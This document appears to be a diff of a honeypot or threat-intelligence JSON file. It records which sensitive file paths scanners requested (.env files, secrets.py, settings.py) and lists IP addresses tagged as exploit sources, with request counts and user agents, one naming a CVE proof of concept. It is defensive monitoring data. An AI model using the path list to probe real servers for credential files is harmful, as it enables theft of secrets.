-      "kind": "environment and app settings",
-      "times_requested": 1,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-14",
-      "last_seen": "2026-12-14"
-    },
-    {
       "path": "queue/.env",
       "kind": "environment and app settings",
       "times_requested": 1,
@@ -6361,14 +6409,6 @@
     },
     {
       "path": "release/.env",
-      "kind": "environment and app settings",
-      "times_requested": 1,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-14",
-      "last_seen": "2026-12-14"
-    },
-    {
-      "path": "releases/.env",
       "kind": "environment and app settings",
       "times_requested": 1,
       "distinct_sources": 1,
@@ -6456,14 +6496,6 @@
       "last_seen": "2026-12-12"
     },
     {
-      "path": "secrets.py",
-      "kind": "environment and app settings",
-      "times_requested": 1,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-14",
-      "last_seen": "2026-12-14"
-    },
-    {
       "path": "sender/.env",
       "kind": "environment and app settings",
       "times_requested": 1,
@@ -6514,6 +6546,14 @@
     {
       "path": "settings.php",
       "kind": "other",
+      "times_requested": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-14",
+      "last_seen": "2026-12-14"
+    },
+    {
+      "path": "settings.py",
+      "kind": "environment and app settings",
       "times_requested": 1,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
@@ -6972,7 +7012,7 @@
       "ip": "146.70.117.111",
       "first_seen": "2026-12-13",
       "last_seen": "2026-12-14",
-      "requests": 831,
+      "requests": 833,
       "kind": "exploit",
       "user_agents": [
         "nemesiis-cve-2026-142748-poc"
@@ -7421,7 +7461,7 @@
       "ip": "198.46.87.192",
       "first_seen": "2026-12-13",
       "last_seen": "2026-12-14",
-      "requests": 1512,
+      "requests": 1571,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0",
@@ -7448,6 +7488,17 @@
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/126.0.0.0 Safari/537.36"
+      ],
+      "source": "observed"
+    },
+    {
+      "ip": "207.246.113.126",
+      "first_seen": "2026-12-14",
+      "last_seen": "2026-12-14",
+      "requests": 3,
+      "kind": "exploit",
+      "user_agents": [
+        "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
       ],
       "source": "observed"
     },
@@ -7522,6 +7573,17 @@
       "first_seen": "2026-12-13",
       "last_seen": "2026-12-13",
       "requests": 44,
+      "kind": "exploit",
+      "user_agents": [
+        "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+      ],
+      "source": "observed"
+    },
+    {
+      "ip": "58.151.88.135",
+      "first_seen": "2026-12-14",
+      "last_seen": "2026-12-14",
+      "requests": 10,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
